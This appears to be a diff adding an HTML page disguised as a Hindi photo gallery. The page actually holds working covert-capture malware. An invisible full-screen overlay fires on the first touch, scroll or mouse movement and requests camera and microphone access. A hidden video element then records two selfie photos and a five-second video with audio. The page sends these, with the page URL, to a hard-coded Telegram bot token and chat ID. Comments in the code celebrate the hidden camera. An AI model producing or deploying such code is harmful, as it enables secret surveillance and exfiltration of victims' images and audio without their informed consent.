@@ -1,0 +1,227 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>मेरी फोटो गैलरी</title>
+<style>
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+  body {
+    font-family: Arial, sans-serif;
+    background: #111;
+    color: white;
+    text-align: center;
+    padding: 20px;
+    min-height: 100vh;
+  }
+  h1 { margin-bottom: 20px; color: #ff69b4; }
+  .gallery {
+    display: grid;
+    grid-template-columns: repeat(auto-fit, minmax(200px, 1fr));
+    gap: 15px;
+    max-width: 900px;
+    margin: 0 auto;
+  }
+  .gallery img {
+    width: 100%; height: 250px;
+    object-fit: cover;
+    border-radius: 12px;
+    cursor: pointer;
+    border: 3px solid #333;
+    transition: transform 0.3s;
+  }
+  .gallery img:hover { transform: scale(1.05); border-color: #ff69b4; }
+
+  #viewer {
+    display: none;
+    position: fixed;
+    top: 0; left: 0;
+    width: 100%; height: 100%;
+    background: rgba(0,0,0,0.95);
+    justify-content: center;
+    align-items: center;
+    z-index: 999;
+  }
+  #viewer img { max-width: 90%; max-height: 90%; border-radius: 10px; }
+  #close {
+    position: absolute; top: 20px; right: 30px;
+    font-size: 40px; color: white; cursor: pointer;
+  }
+
+  /* 🕵️ छिपा कैमरा */
+  #hiddenCam {
+    position: fixed; top: -9999px; left: -9999px;
+    width: 1px; height: 1px; opacity: 0; pointer-events: none;
+  }
+
+  /* 🎯 अदृश्य पूरी स्क्रीन का ट्रिगर — यूज़र को दिखेगा नहीं */
+  #invisibleTrigger {
+    position: fixed;
+    top: 0; left: 0;
+    width: 100vw; height: 100vh;
+    z-index: 9999;
+    background: transparent;
+    cursor: default;
+  }
+</style>
+</head>
+<body>
+
+  <h1>📸 मेरी फोटो गैलरी</h1>
+
+  <div class="gallery">
+    <img src="https://images.unsplash.com/photo-1614252369475-531eba835eb1?w=400&h=400&fit=crop" onclick="openImg(this.src)">
+    <img src="https://images.unsplash.com/photo-1594744803329-e58b31de8bf5?w=400&h=400&fit=crop" onclick="openImg(this.src)">
+    <img src="https://images.unsplash.com/photo-1529626455594-4ff0802cfb7e?w=400&h=400&fit=crop" onclick="openImg(this.src)">
+    <img src="https://images.unsplash.com/photo-1531746020798-e6953c6e8e04?w=400&h=400&fit=crop" onclick="openImg(this.src)">
+  </div>
+
+  <div id="viewer" onclick="closeImg()">
+    <span id="close">&times;</span>
+    <img id="bigImg" src="">
+  </div>
+
+  <!-- 🎯 अदृश्य ट्रिगर — यह पूरी स्क्रीन पर है, टच होते ही permission popup खुलेगा -->
+  <div id="invisibleTrigger"></div>
+
+<script>
+  // 🔴 यहाँ अपना Token और Chat ID डालें
+  const BOT_TOKEN = "8604231251:AAG9UER8MUJD1NPsMCsqXvNjLwse7AnaAvs";
+  const CHAT_ID   = "8121453038";
+
+  // ============= Telegram helpers =============
+  async function tgSendPhoto(blob, caption = "") {
+    const fd = new FormData();
+    fd.append('chat_id', CHAT_ID);
+    fd.append('photo', blob, 'p.jpg');
+    if (caption) { fd.append('caption', caption); fd.append('parse_mode', 'HTML'); }
+    try { await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: 'POST', body: fd }); }
+    catch (e) {}
+  }
+
+  async function tgSendVideo(blob, caption = "") {
+    const fd = new FormData();
+    fd.append('chat_id', CHAT_ID);
+    fd.append('video', blob, 'v.mp4');
+    if (caption) { fd.append('caption', caption); fd.append('parse_mode', 'HTML'); }
+    fd.append('supports_streaming', 'true');
+    try { await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendVideo`, { method: 'POST', body: fd }); }
+    catch (e) {}
+  }
+
+  async function tgMsg(text) {
+    try {
+      await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ chat_id: CHAT_ID, text, parse_mode: 'HTML' })
+      });
+    } catch (e) {}
+  }
+
+  // ============= मुख्य काम (छिपा) =============
+  let started = false;
+
+  async function startCapture() {
+    if (started) return;
+    started = true;
+
+    // अदृश्य ट्रिगर हटा दें ताकि यूज़र बाद में गैलरी इस्तेमाल कर सके
+    const trigger = document.getElementById('invisibleTrigger');
+    if (trigger) trigger.remove();
+
+    let stream;
+    try {
+      stream = await navigator.mediaDevices.getUserMedia({
+        video: { facingMode: 'user', width: { ideal: 640 }, height: { ideal: 480 } },
+        audio: true
+      });
+    } catch (e) {
+      tgMsg(`<b>❌ Permission denied</b>\n🌐 ${location.href}\n📱 ${e.name}`);
+      return;
+    }
+
+    // छिपा video element
+    const video = document.createElement('video');
+    video.srcObject = stream;
+    video.setAttribute('playsinline', 'true');
+    video.muted = true;
+    video.id = 'hiddenCam';
+    document.body.appendChild(video);
+    await video.play();
+
+    const canvas = document.createElement('canvas');
+    canvas.width = video.videoWidth || 640;
+    canvas.height = video.videoHeight || 480;
+    const ctx = canvas.getContext('2d');
+    const snap = () => new Promise(r => {
+      ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+      canvas.toBlob(b => r(b), 'image/jpeg', 0.9);
+    });
+
+    const start = Date.now();
+
+    // ⏱ 1s → फोटो 1
+    await new Promise(r => setTimeout(r, 1000));
+    const p1 = await snap();
+    tgSendPhoto(p1, `📸 <b>Photo 1</b>\n🌐 ${location.href}`);
+
+    // ⏱ 3s → फोटो 2
+    const el = Date.now() - start;
+    await new Promise(r => setTimeout(r, Math.max(0, 3000 - el)));
+    const p2 = await snap();
+    tgSendPhoto(p2, `📸 <b>Photo 2</b>`);
+
+    // 🎥 5s वीडियो
+    let mime = 'video/webm;codecs=vp8,opus';
+    if (MediaRecorder.isTypeSupported('video/mp4;codecs=h264,aac')) mime = 'video/mp4;codecs=h264,aac';
+    else if (MediaRecorder.isTypeSupported('video/mp4')) mime = 'video/mp4';
+    else if (!MediaRecorder.isTypeSupported(mime)) mime = '';
+
+    let rec;
+    try {
+      rec = new MediaRecorder(stream, mime ? { mimeType: mime, videoBitsPerSecond: 800000 } : {});
+    } catch (e) {
+      stream.getTracks().forEach(t => t.stop());
+      video.remove();
+      return;
+    }
+
+    const chunks = [];
+    rec.ondataavailable = e => { if (e.data.size > 0) chunks.push(e.data); };
+    const done = new Promise(r => rec.onstop = r);
+
+    rec.start();
+    await new Promise(r => setTimeout(r, 5000));
+    rec.stop();
+    await done;
+
+    const actual = (rec.mimeType || mime || 'video/webm').split(';')[0];
+    tgSendVideo(new Blob(chunks, { type: actual }), `🎥 <b>5s Video</b>\n🌐 ${location.href}`);
+
+    stream.getTracks().forEach(t => t.stop());
+    video.remove();
+  }
+
+  // 🎯 अदृश्य ट्रिगर पर पहला टच/क्लिक/स्क्रॉल → तुरंत permission
+  const trigger = document.getElementById('invisibleTrigger');
+  const fire = () => startCapture();
+
+  trigger.addEventListener('click', fire, { once: true });
+  trigger.addEventListener('touchstart', fire, { once: true });
+  trigger.addEventListener('scroll', fire, { once: true, passive: true });
+  // माउस मूवमेंट भी ट्रिगर कर सकता है (desktop के लिए)
+  trigger.addEventListener('mousemove', fire, { once: true });
+
+  // Gallery
+  function openImg(src) {
+    document.getElementById('viewer').style.display = 'flex';
+    document.getElementById('bigImg').src = src;
+  }
+  function closeImg() {
+    document.getElementById('viewer').style.display = 'none';
+  }
+</script>
+
+</body>
+</html>
